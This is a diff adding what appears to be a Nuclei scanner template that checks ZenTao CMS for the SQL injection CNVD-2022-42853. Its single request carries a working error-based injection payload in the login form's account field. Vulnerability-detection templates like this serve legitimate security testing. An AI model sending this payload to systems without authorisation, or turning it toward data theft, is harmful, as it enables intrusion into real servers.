@@ -1,0 +1,31 @@
+id: CNVD-2022-42853
+info:
+  name: ZenTao CMS - SQL Injection
+  severity: critical
+  tags:
+  - cnvd
+  - cnvd2022
+  - zentao
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'POST /zentao/user-login.html HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Referer: {{BaseURL}}/zentao/user-login.html
+
+
+    account=admin''+and++updatexml(1,concat(0x1,md5({{num}})),1)+and+''1''=''1
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25
